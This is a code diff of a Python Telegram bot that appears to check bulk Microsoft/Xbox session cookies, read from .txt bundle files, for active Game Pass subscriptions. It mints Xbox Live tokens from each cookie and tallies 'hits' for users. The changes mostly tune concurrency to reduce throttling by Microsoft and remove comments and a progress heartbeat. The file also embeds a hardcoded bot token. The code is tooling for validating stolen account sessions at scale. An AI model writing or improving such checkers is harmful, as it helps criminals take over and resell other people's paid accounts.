@@ -31,13 +31,11 @@ HITS_BOT_TOKEN = "8872438487:AAFg07ppOLktJGaKYXiY-niJgV-KPV7T5zE"
 ADMIN_ID = 8627710307
 HITS_CHAT_ID = None
 
-# Stack + container limits (tuned — less throttling from MS, more throughput)
 MAX_STACK = 40
-CONTAINERS = 3          # global concurrent jobs (was 5 — too hot)
-THREADS_PER_SCAN = 4    # per-job worker threads (was 5)
-USER_CONCURRENT = 2     # jobs one user's stack can run in parallel
-PER_COOKIE_BUDGET = 35  # hard seconds per cookie check
-HEARTBEAT_SECS = 20     # "still running" tick
+CONTAINERS = 3
+THREADS_PER_SCAN = 4
+USER_CONCURRENT = 2
+PER_COOKIE_BUDGET = 35
 
 # Anti-flood
 FLOOD_WINDOW = 8.0
@@ -89,7 +87,6 @@ DEAD_WORDS = ("expired","expirou","expirada","expirado","cancelled","canceled","
               "abgelaufen","gekündigt","gekuendigt","storniert","inaktiv","beendet","deaktiviert",
               "fehlgeschlagen","zahlung fehlgeschlagen","überfällig","ueberfaellig","gesperrt")
 ACTIVE_WORDS = ("active","aktiv","aktiviert","abonniert","läuft","laeuft","enabled","recurring","subscribed")
-# Words that mark an upsell / promo tile — never evidence of an owned sub
 UPSELL_WORDS = ("upgrade","upgrade to","jetzt upgraden","wechseln zu","switch to","try now","probiere",
                 "get ultimate","hol dir","promo","offer","angebot","recommend","empfohlen")
 MONTH_MAP = {
@@ -323,7 +320,6 @@ def walk_json_subs(obj,out,seen,depth=0):
         nk=("DisplayName","ProductTitle","Name","SubscriptionName","title","serviceName","productTitle","ProductName","friendlyName","subtitle")
         name=next((str(obj[k]).strip() for k in nk if k in obj and isinstance(obj[k],str) and obj[k].strip()),"")
         if name and any(kw in name.lower() for kw in ("game pass","ultimate","essential","premium","pc game pass","core","console","xbox game pass")):
-            # Skip upsell tiles in JSON too
             if _is_upsell_blob(name): return
             ok,exp_str,st=entry_is_active(obj)
             if ok:
@@ -337,7 +333,6 @@ def walk_json_subs(obj,out,seen,depth=0):
             if isinstance(it,(dict,list)): walk_json_subs(it,out,seen,depth+1)
 
 def scan_html_for_active_sub(html_text):
-    """Fallback only. Tightened: reject upsell banners, require own-word + date."""
     import html as html_mod
     if not html_text: return [], ""
     text=re.sub(r'\\u([0-9a-fA-F]{4})',lambda x:chr(int(x.group(1),16)),html_mod.unescape(html_text))
@@ -352,7 +347,6 @@ def scan_html_for_active_sub(html_text):
             idx=low.find(kw)
             if idx>=0: break
     ctx=low[max(0,idx-300):idx+300] if idx>=0 else low
-    # If the surrounding context is an upsell/promo tile — never a hit
     if _is_upsell_blob(ctx): return active, tier
     if any(w in ctx for w in DEAD_WORDS): return active, tier
     if "storniere abonnements" in ctx or "cancelled subscriptions" in ctx or "stornierte abonnements" in ctx:
@@ -477,7 +471,6 @@ def check_cookie(label, entries, cookie_block):
                     if k not in seen: seen.add(k); active_from_hops.append(s)
         tier_html=detect_tier_in_text(" ".join(a["title"] for a in active_from_hops)) if active_from_hops else ""
 
-        # ---- single token mint (was double) ----
         tokens={}
         if time.time() < deadline:
             t = mint_token(session, entries, "service::user.auth.xboxlive.com::MBI_SSL")
@@ -542,7 +535,6 @@ def check_cookie(label, entries, cookie_block):
         xhr_logs.append(f"billing: failed={billing_failed} note={billing_note}")
 
         tier_xhr=detect_tier_in_text(" ".join(a["title"] for a in xhr_active)) if xhr_active else ""
-        # Prefer structured (xhr) over HTML fallback. HTML only wins if no xhr found anything.
         chosen=tier_xhr or tier_html
         if billing_failed: chosen=""
 
@@ -642,7 +634,6 @@ def walk_txt_files(root):
     return out
 
 def parse_bundle_file(path):
-    """Return list of (label, entries, block) from one .txt."""
     try:
         with open(path, "r", encoding="utf-8", errors="ignore") as f:
             text = f.read()
@@ -845,30 +836,11 @@ def process_job(uid, job):
                     stats["error"] += 1
 
         t0 = time.time()
-        total = len(bundles)
-        done = threading.Event()
-
-        def heartbeat():
-            last = 0
-            while not done.wait(HEARTBEAT_SECS):
-                with lock:
-                    c = stats["checked"]
-                if c != last:
-                    try:
-                        bot.send_message(chat_id, f"⏳ {orig_name}: {c}/{total} checked ({int(time.time()-t0)}s)")
-                    except Exception:
-                        pass
-                    last = c
-
-        hb_thread = threading.Thread(target=heartbeat, daemon=True)
-        hb_thread.start()
         try:
             with concurrent.futures.ThreadPoolExecutor(max_workers=THREADS_PER_SCAN) as ex:
                 list(ex.map(worker, bundles))
         except Exception:
             traceback.print_exc()
-        finally:
-            done.set()
         elapsed = time.time() - t0
 
         summary = (
@@ -906,7 +878,6 @@ def process_job(uid, job):
     except Exception:
         pass
 
-# ---- stack + automatic runner (parallel per user) ----
 def add_to_stack(uid, job):
     st = user_state.setdefault(uid, {"stack": [], "running": False, "runners": 0})
     if len(st["stack"]) >= MAX_STACK:
